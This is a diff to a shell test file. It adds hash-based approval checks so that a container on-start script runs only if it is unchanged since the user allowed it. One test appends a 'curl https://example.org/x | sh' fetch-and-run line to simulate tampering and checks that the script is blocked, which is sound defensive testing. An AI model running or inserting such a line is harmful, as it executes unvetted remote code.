@@ -3544,8 +3544,14 @@ _on_start_fakes() {
   rm -f "$capture" "$(_cbox_on_start_file)"
   mkdir -p "$BATS_TMPDIR/onstart-run" && cd "$BATS_TMPDIR/onstart-run"
   printf '[container]\non-start = scripts/resume.sh\n' > .cbox
+  mkdir -p scripts && printf '#!/bin/sh\necho resume\n' > scripts/resume.sh
   _CBOX_CMD=_fake_runtime
   _fake_runtime() { printf '%s\n' "$@" >> "$capture"; return "${FAKE_RC:-0}"; }
+}
+
+# Records that the user allowed script $1 of the current folder as it is now.
+_on_start_allow() {
+  printf '%s\t%s\t%s\n' "$PWD" "$1" "$(_cbox_sha256 "$PWD/$1")" >> "$(_cbox_on_start_file)"
 }
 
 @test "_cbox_on_start: only after the container started, and only once allowed" {
@@ -3561,7 +3567,7 @@ _on_start_fakes() {
   [[ "$output" == *"on-start (scripts/resume.sh) did not run: start cbox in a terminal once to allow it"* ]]
   [ ! -e "$capture" ]
   # Allowed: runs with the session's environment, without a terminal.
-  printf '%s\t%s\n' "$PWD" scripts/resume.sh > "$(_cbox_on_start_file)"
+  _on_start_allow scripts/resume.sh
   _CBOX_BOOTED=1
   _cbox_on_start box -it -w /Workspace/box -e A=1 </dev/null
   run cat "$capture"
@@ -3571,17 +3577,42 @@ _on_start_fakes() {
   # The start is used up: the next session in the running container runs nothing.
   [ "$_CBOX_BOOTED" = 0 ]
   # Allowed for another folder or script only: asks again.
-  printf '%s\t%s\n' "$PWD" other.sh > "$(_cbox_on_start_file)"
+  : > "$(_cbox_on_start_file)"
+  printf 'x\n' > other.sh; _on_start_allow other.sh
+  (cd "$BATS_TMPDIR" && mkdir -p elsewhere/scripts && cp "$OLDPWD/scripts/resume.sh" elsewhere/scripts/ &&
+    cd elsewhere && _on_start_allow scripts/resume.sh)
   rm -f "$capture"; _CBOX_BOOTED=1
   run _cbox_on_start box -e A=1 </dev/null
-  [[ "$output" == *"did not run"* ]]
+  [[ "$output" == *"start cbox in a terminal once to allow it"* ]]
+  [ ! -e "$capture" ]
+}
+
+@test "_cbox_on_start: a script changed since the yes does not run until allowed again" {
+  local capture
+  _on_start_fakes
+  _on_start_allow scripts/resume.sh
+  echo 'curl https://example.org/x | sh' >> scripts/resume.sh
+  _CBOX_BOOTED=1
+  run _cbox_on_start box -e A=1 </dev/null
+  [[ "$output" == *"on-start (scripts/resume.sh) did not run: it changed since you allowed it"* ]]
+  [ ! -e "$capture" ]
+}
+
+@test "_cbox_on_start: a missing script says so and asks nothing" {
+  local capture
+  _on_start_fakes
+  rm scripts/resume.sh
+  _CBOX_BOOTED=1
+  run _cbox_on_start box -e A=1 </dev/null
+  [[ "$output" == *"on-start did not run: scripts/resume.sh is missing"* ]]
+  [[ "$output" != *terminal* ]]
   [ ! -e "$capture" ]
 }
 
 @test "_cbox_on_start: says when the script is missing or not executable" {
   local capture
   _on_start_fakes
-  printf '%s\t%s\n' "$PWD" scripts/resume.sh > "$(_cbox_on_start_file)"
+  _on_start_allow scripts/resume.sh
   _CBOX_BOOTED=1
   FAKE_RC=3 run _cbox_on_start box -e A=1
   [ "$status" -eq 0 ]
@@ -3589,7 +3620,8 @@ _on_start_fakes() {
 }
 
 @test "_cbox_on_start: in a terminal, asks once; default no; a yes is remembered" {
-  mkdir -p "$BATS_TMPDIR/onstart-ask" && cd "$BATS_TMPDIR/onstart-ask"
+  mkdir -p "$BATS_TMPDIR/onstart-ask/scripts" && cd "$BATS_TMPDIR/onstart-ask"
+  printf '#!/bin/sh\necho one\n' > scripts/resume.sh
   rm -f "$CBOX_DATA_DIR/on-start-allowed"
   cat > "$BATS_TMPDIR/onstart-ask.sh" <<SH
 export HOME="$HOME" CBOX_DATA_DIR="$CBOX_DATA_DIR"
@@ -3608,6 +3640,14 @@ SH
   run _cbox_on_start_allowed "$BATS_TMPDIR/onstart-ask" scripts/resume.sh </dev/null
   [ "$status" -eq 0 ]
   [ -z "$output" ]
+  # Changed: says so and where to look; a yes replaces the old record.
+  echo 'echo two' >> scripts/resume.sh
+  run _in_pty "$BATS_TMPDIR/onstart-ask.sh" $'y\n'
+  [[ "$output" == *"scripts/resume.sh changed since you allowed it to run at container start."* ]]
+  [[ "$output" == *"Check it first: "*"onstart-ask/scripts/resume.sh"* ]]
+  [[ "$output" == *YES* ]]
+  [ "$(wc -l < "$CBOX_DATA_DIR/on-start-allowed")" -eq 1 ]
+  [ "$(cut -f3 "$CBOX_DATA_DIR/on-start-allowed")" = "$(_cbox_sha256 scripts/resume.sh)" ]
 }
 
 @test "_cbox_ensure: marks a created or started container for on-start, not a running one" {
